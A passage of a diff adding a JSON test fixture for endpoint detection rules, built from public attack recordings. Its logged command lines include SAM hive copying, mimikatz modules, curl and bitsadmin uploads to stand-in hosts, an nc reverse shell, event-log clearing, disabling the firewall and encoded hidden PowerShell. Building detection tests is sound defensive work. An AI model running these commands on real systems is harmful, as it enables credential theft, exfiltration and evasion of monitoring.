+   }
+  },
+  {
+   "rule": "rule.credential_store_copied",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Program Files\\Raccine\\yara64.exe",
+     "parent": "C:\\Program Files\\Raccine\\Raccine.exe",
+     "line": "\"C:\\Program Files\\Raccine\\yara64.exe\" \"C:\\Program Files\\Raccine\\yara\\gen_raccine_kills.yar\" C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\RaccineUserContext\\Rac10A6.tmp  -d  Name=\"powershell.exe\" -d  ExecutablePath=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -d  CommandLine=\"'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe' & {write-host \\''\\''$shadowlist = get-wmiobject win32_shadowcopy$volumenumbers = foreach($shadowcopy in $shadowlist){$shadowcopy.DeviceObject[-1]}$maxvolume = ($volumenumbers | Sort-Object -Descending)[0]$shadowpath = \\''\\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy\\'' + $maxvolume + \\''\\Windows\\System32\\config\\SAM\\''$mydump = $ENV:temp + '\\' + 'myhive'[System.IO.File]::Copy($shadowpath , $mydump)} mp)} \" -d  TimeSinceExeCreation=1878  -d  ParentName=\"powershell.exe\" -d  ParentExecutablePath=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -d  ParentCommandLine=\"'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe' \" -d  ParentTimeSinceExeCreation=1878  -",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1562.001/atomic_red_team/windows-sysmon_raccine.log",
+    "place": 555
+   }
+  },
+  {
+   "rule": "rule.credential_theft_tool",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\Administrator\\Downloads\\mimikatz_trunk\\x64\\mimikatz.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "mimikatz.exe",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1003/credential_extraction/mimikatzwindows-sysmon.log",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.credential_theft_tool",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\Administrator\\Downloads\\mimikatz_trunk\\x64\\mimikatz.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "mimikatz  \"\"misc::skeleton misc::memssp misc::regedit misc::taskmgr misc::ncroutemon misc::detours misc::wifi misc::addsid\"\"",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1070/illegal_log_deletion/logAllMimikatzModules.log",
+    "place": 10
+   }
+  },
+  {
+   "rule": "rule.credential_theft_tool",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\Administrator\\Downloads\\mimikatz_trunk\\x64\\mimikatz.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "mimikatz  \"\"crypto::capi crypto::cng crypto::certificates /export crypto::keys /export crypto::providers crypto::stores crypto::sc crypto::scauth\"\"",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1070/illegal_log_deletion/logAllMimikatzModules.log",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.data_sent_from_command_line",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "line": "\"C:\\Windows\\system32\\cmd.exe\" /c \"C:\\Windows\\System32\\Curl.exe -T c:\\temp\\atomictestfile.txt www.example.com & C:\\Windows\\System32\\Curl.exe --upload-file c:\\temp\\atomictestfile.txt www.example.com & C:\\Windows\\System32\\Curl.exe -d c:\\temp\\atomictestfile.txt www.example.com & C:\\Windows\\System32\\Curl.exe --data c:\\temp\\atomictestfile.txt www.example.com\"",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1105/atomic_red_team/windows-security.log",
+    "place": 68
+   }
+  },
+  {
+   "rule": "rule.data_sent_from_command_line",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "line": "\"C:\\Windows\\system32\\cmd.exe\" /c \"bitsadmin.exe /create AtomicBITS & bitsadmin.exe /addfile AtomicBITS https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md %%temp%%\\bitsadmin3_flag.ps1 & bitsadmin.exe /setnotifycmdline AtomicBITS C:\\Windows\\system32\\notepad.exe \"\" & bitsadmin.exe /resume AtomicBITS & timeout 5 & bitsadmin.exe /complete AtomicBITS\" ",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\bitsadmin.exe",
+     "parent": 0,
+     "line": "bitsadmin.exe /transfer \"UploadJob\" /upload https://example.invalid/upload C:\\Users\\Public\\Documents\\archive.zip",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1197/atomic_red_team/windows-sysmon.log",
+    "place": 129
+   }
+  },
+  {
+   "rule": "rule.data_sent_from_command_line",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "line": "\"C:\\Windows\\system32\\cmd.exe\" /c \"echo \"This is an Atomic Test File\" c:\\temp\\atomictestfile.txt & C:\\Windows\\System32\\Curl.exe -T c:\\temp\\atomictestfile.txt www.example.com & C:\\Windows\\System32\\Curl.exe --upload-file c:\\temp\\atomictestfile.txt www.example.com & C:\\Windows\\System32\\Curl.exe -d c:\\temp\\atomictestfile.txt www.example.com & C:\\Windows\\System32\\Curl.exe --data c:\\temp\\atomictestfile.txt www.example.com\" ",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1105/atomic_red_team/windows-sysmon_curl_upload.log",
+    "place": 338
+   }
+  },
+  {
+   "rule": "rule.event_logs_cleared_or_disabled",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "line": "\"C:\\Windows\\system32\\cmd.exe\" /c \"wevtutil cl System\" ",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\wevtutil.exe",
+     "parent": 0,
+     "line": "wevtutil  cl System ",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1070.001/atomic_red_team/windows-sysmon.log",
+    "place": 4286
+   }
+  },
+  {
+   "rule": "rule.event_logs_cleared_or_disabled",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\auditpol.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "auditpol  /set /subcategory:{0CCE922B-69AE-11D9-BED3-505054503030} /success:disable",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1562.002/auditpol_tampering/auditpol_tampering_sysmon.log",
+    "place": 10
+   }
+  },
+  {
+   "rule": "rule.event_logs_cleared_or_disabled",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\wevtutil.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "wevtutil.exe  sl Security /e:false",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1070.001/ssa_wevtutil/disable_evt.log",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.exec_from_suspicious_folder",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\Tasks\\nc.exe",
+     "parent": "C:\\Windows\\SysWOW64\\sdiagnhost.exe",
+     "line": "\"C:\\Windows\\Tasks\\nc.exe\" -e cmd.exe 10.0.76.189 4242",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1204/snapattack/snapattack.log",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.exec_from_suspicious_folder",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "line": "\"C:\\Windows\\system32\\cmd.exe\" /c C:\\users\\Public\\QKumYdZSplan.exe 8 LAN",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Users\\Public\\QKumYdZSplan.exe",
+     "parent": 0,
+     "line": "C:\\users\\Public\\QKumYdZSplan.exe  8 LAN",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1059.003/ryuk/windows-sysmon.log",
+    "place": 1392
+   }
+  },
+  {
+   "rule": "rule.exec_from_suspicious_folder",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\vagrant\\Desktop\\14732e1ceb61b2168cf8df26ca815267e9e3ef84.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Users\\vagrant\\Desktop\\14732e1ceb61b2168cf8df26ca815267e9e3ef84.exe\" ",
+     "user": "person"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Users\\Public\\mTEJH.exe",
+     "parent": 0,
+     "line": "\"C:\\users\\Public\\mTEJH.exe\" C:\\Users\\vagrant\\Desktop\\14732e1ceb61b2168cf8df26ca815267e9e3ef84.exe",
+     "user": "person"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/malware/ryuk/windows-sysmon.log",
+    "place": 1301
+   }
+  },
+  {
+   "rule": "rule.exfiltration_and_tunnel_tool_names",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\Administrator\\Downloads\\ngrok-v3-stable-windows-amd64\\ngrok.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "ngrok.exe  http 80",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1572/ngrok/windows-sysmon.log",
+    "place": 7
+   }
+  },
+  {
+   "rule": "rule.exfiltration_and_tunnel_tool_names",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\Administrator\\Downloads\\plink.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Users\\Administrator\\Downloads\\plink.exe\" ",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1572/plink/4688-windows-security.log",
+    "place": 5
+   }
+  },
+  {
+   "rule": "rule.exfiltration_and_tunnel_tool_names",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\Administrator\\Downloads\\ngrok-v3-stable-windows-amd64\\ngrok.exe",
+     "parent": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "line": "\"C:\\Users\\Administrator\\Downloads\\ngrok-v3-stable-windows-amd64\\ngrok.exe\" tcp 22",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1572/ngrok/windows-sysmon.log",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.firewall_turned_off",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\netsh.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "netsh  advfirewall set currentprofile state off ",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1562.004/atomic_red_team/windows-sysmon.log",
+    "place": 13274
+   }
+  },
+  {
+   "rule": "rule.firewall_turned_off",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "line": "\"powershell.exe\" -noninteractive -encodedcommand WwBDAG8AbgBzAG8AbABlAF0AOgA6AEkAbgBwAHUAdABFAG4AYwBvAGQAaQBuAGcAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFQAZQB4AHQALgBVAFQARgA4AEUAbgBjAG8AZABpAG4AZwAgACQAZgBhAGwAcwBlADsAIABJAG0AcABvAHIAdAAtAE0AbwBkAHUAbABlACAAIgBDADoAXABBAHQAbwBtAGkAYwBSAGUAZABUAGUAYQBtAFwAaQBuAHYAbwBrAGUALQBhAHQAbwBtAGkAYwByAGUAZAB0AGUAYQBtAFwASQBuAHYAbwBrAGUALQBBAHQAbwBtAGkAYwBSAGUAZABUAGUAYQBtAC4AcABzAGQAMQAiACAALQBGAG8AcgBjAGUACgBJAG4AdgBvAGsAZQAtAEEAdABvAG0AaQBjAFQAZQBzAHQAIAAiAFQAMQA1ADYAMgAuADAAMAA0ACIAIAAtAEMAbwBuAGYAaQByAG0AOgAkAGYAYQBsAHMAZQAgAC0AVABpAG0AZQBvAHUAdABTAGUAYwBvAG4AZABzACAAMwAwADAAIAAtAEUAeABlAGMAdQB0AGkAbwBuAEwAbwBnAFAAYQB0AGgAIABDADoAXABBAHQAbwBtAGkAYwBSAGUAZABUAGUAYQBtAFwAYQB0AGMAXwBlAHgAZQBjAHUAdABpAG8AbgAuAGMAcwB2AA==",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": 0,
+     "line": "\"C:\\Windows\\system32\\cmd.exe\" /c \"netsh advfirewall set currentprofile state off\" ",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1562.004/atomic_red_team/windows-sysmon.log",
+    "place": 13288
+   }
+  },
+  {
+   "rule": "rule.mmc_spawns_shell",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\mmc.exe",
+     "line": "\"C:\\Windows\\System32\\cmd.exe\" /c powershell.exe -NoP -NonI -W Hidden -Enc dAByAHkAewAkAHIAPQAgACgAJgB7AGUAYwBoAG8AIABoAHQAdABwAHMAOgAvAC8AMQAwAC4AMwAuADEAMAAuADYAOgA4ADUAMwAxADsAIABuAGUAdAAgAHUAcwBlAHIAIAAvAGQAbwBtAGEAaQBuADsAIABrAGkAcAB1AGsAaQByAGEAIAAvAGEAbABsAH0AIAB8AG8AdQB0AC0AcwB0AHIAaQBuAGcAKQArACAAJABFAHIAcgBvAHIAIAB9AGMAYQB0AGMAaAB7ACQAXwAuAFQAbwBTAHQAcgBpAG4AZwAoACkAfQAgADsAJAB3AD0AIgBoAHQAdABwADoALwAxADAALgAzAC4AMQAwAC4AOAAvAHcAZQBiAGgAbwBvAGsAIgA7AHQAcgB5AHsAaQB3AHIAIAAtAFUAcwBlAEIAYQBzAGkAYwBQAGEAcgBzAGkAbgBnACAALQBVAHIAaQAgACQAdwAgAC0AQgBvAGQAeQAgACQAcgAgAC0ATQBlAHQAaABvAGQAIABQAHUAdAB9AGMAYQB0AGMAaAB7AGMAdQByAGwALgBlAHgAZQAgAC0AawAgACQAdwAgAC0ALQBkAGEAdABhAC0AYgBpAG4AYQByAHkAIAAkAHIAfQA=",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1505.003/wsus-sa-windows-sysmon.log",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.mmc_spawns_shell",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\mmc.exe",
+     "line": "\"C:\\Windows\\System32\\cmd.exe\" /Q /c cd \\ 1> \\\\127.0.0.1\\ADMIN$\\__16373 2>&1",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1021.003/impacket/windows-sysmon.log",
+    "place": 3014
+   }
+  },
+  {
+   "rule": "rule.mmc_spawns_shell",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\mmc.exe",
+     "line": "\"C:\\Windows\\System32\\cmd.exe\" /Q /c whoami 1> \\\\127.0.0.1\\ADMIN$\\__16373 2>&1",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1021.003/impacket/windows-sysmon.log",
+    "place": 2995
+   }
+  },
+  {
+   "rule": "rule.new_credentials_logon",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 9,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "Negotiate",
+     "src_ip": "::1",
+     "workstation": "",
+     "account": "Administrator",
+     "domain": "ATTACKRANGE"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1550.002/atomic_red_team/windows-security.log",
+    "place": 24
+   }
+  },
+  {
+   "rule": "rule.offensive_discovery_tool_names",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "line": "\"C:\\Windows\\system32\\cmd.exe\" /c \"C:\\AtomicRedTeam\\atomics\\T1087.002\\src\\AdFind.exe -f (objectcategory=organizationalUnit)\" ",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\AtomicRedTeam\\atomics\\T1087.002\\src\\AdFind.exe",
+     "parent": 0,
+     "line": "C:\\AtomicRedTeam\\atomics\\T1087.002\\src\\AdFind.exe  -f (objectcategory=organizationalUnit) ",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1482/atomic_red_team/windows-sysmon.log",
+    "place": 457
+   }
+  },
+  {
+   "rule": "rule.offensive_discovery_tool_names",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "line": "\"C:\\Windows\\system32\\cmd.exe\" /c \"C:\\AtomicRedTeam\\atomics\\T1087.002\\src\\AdFind.exe -gcb -sc trustdmp\" ",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\AtomicRedTeam\\atomics\\T1087.002\\src\\AdFind.exe",
+     "parent": 0,
+     "line": "C:\\AtomicRedTeam\\atomics\\T1087.002\\src\\AdFind.exe  -gcb -sc trustdmp ",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1482/atomic_red_team/windows-sysmon.log",
+    "place": 435
+   }
+  },
+  {
+   "rule": "rule.office_or_reader_spawns_from_user_writable_folder",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Program Files (x86)\\Foxit Software\\Foxit PDF Reader\\FoxitPDFReader.exe",
+     "parent": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\is-MQ6GS.tmp\\FoxitPDFReader121_enu_Setup_Prom.tmp",
+     "line": "\"C:\\Program Files (x86)\\Foxit Software\\Foxit PDF Reader\\FoxitPDFReader.exe\"",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Users\\Administrator\\AppData\\Roaming\\Foxit Software\\Addon\\Foxit PDF Reader\\FoxitPDFReaderUpdater.exe",
+     "parent": 0,
+     "line": "\"C:\\Users\\Administrator\\AppData\\Roaming\\Foxit Software\\Addon\\Foxit PDF Reader\\FoxitPDFReaderUpdater.exe\"  -updater -type \"Auto Updater\" -hwnd 66498 -bnoshowtip -readerpath \"C:\\Program Files (x86)\\Foxit Software\\Foxit PDF Reader\\\" -regpath \"HKEY_CURRENT_USER\\Software\\Foxit Software\\Foxit PDF Reader 12.0\" -version \"12.1.0.15250\" -readerlang \"en-US\" -UpdateMode \"1\"",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1566.001/phishing_pdf_uri/sysmon.log",
+    "place": 307
+   }
+  },
+  {
+   "rule": "rule.office_or_script_host_spawns_compiler",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cscript.exe",
+     "parent": "C:\\Windows\\System32\\wscript.exe",
+     "line": "\"C:\\Windows\\System32\\cscript.exe\" -e:{F414C262-6AC0-11CF-B6D1-00AA00BBBB58} C:\\Temp\\dasdasd.js",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+     "parent": 0,
+     "line": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\" /noconfig /fullpaths @\"C:\\Users\\Administrator\\AppData\\Local\\Temp\\1o5xmfri\\1o5xmfri.cmdline\"",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/malware/ransomware_ttp/data2/windows-sysmon.log",
+    "place": 1828
+   }
+  },
+  {
+   "rule": "rule.office_spawns_lolbin",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Program Files\\Microsoft Office\\Root\\Office16\\EXCEL.EXE\" \"C:\\Users\\Administrator\\Desktop\\5952598816096256\\document-752139500.xlsm\"",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\rundll32.exe",
+     "parent": 0,
+     "line": "rundll32 ..\\oepddl.igk2,DllRegisterServer",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1566.001/macro/windows-sysmon_icedid.log",
+    "place": 2555
+   }
+  },
+  {
+   "rule": "rule.office_spawns_lolbin",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Program Files\\Microsoft Office\\Root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\Administrator\\Downloads\\Atomic.doc\" /o \"\"",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\bitsadmin.exe",
+     "parent": 0,
+     "line": "bitsadmin.exe /transfer /Download /priority Foreground url https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md %%temp%%\\bitsadmin1_flag.ps1",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1566.001/macro/windows-sysmon_macros.log",
+    "place": 4357
+   }
+  },
+  {
+   "rule": "rule.office_spawns_lolbin",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\certutil.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "line": "certutil -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt Atomic-license.txt",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1566.001/macro/windows-sysmon_macros.log",
+    "place": 4111
+   }
+  },
+  {
+   "rule": "rule.office_spawns_script_host",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "line": "\"C:\\Windows\\System32\\cmd.exe\" /c cscript.exe",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1566.002/atomic_red_team/windows-sysmon.log",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.office_spawns_script_host",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Program Files\\Microsoft Office\\Root\\Office16\\WINWORD.EXE\" /n \"C:\\Temp\\latest_trickbot_spear.doc\" /o \"\"",
+     "user": "administrator"
+    },
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": 0,
+     "line": "cmd /c c:\\programdata\\boxDelInd.hta",
+     "user": "administrator"
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/malware/trickbot/spear_phish/windows-sysmon.log",
+    "place": 14140
+   }
+  },
+  {
+   "rule": "rule.office_spawns_script_host",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cscript.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "line": "cscript.exe",
+     "user": "administrator"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1566.001/macro/windows-sysmon_wsh.log",
+    "place": 1479
+   }
+  },
+  {
+   "rule": "rule.pasted_command_from_explorer",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\"                                                                                                                                                                                                                                                                                                                                 -WindowStyle hidden -ep bypas -enc 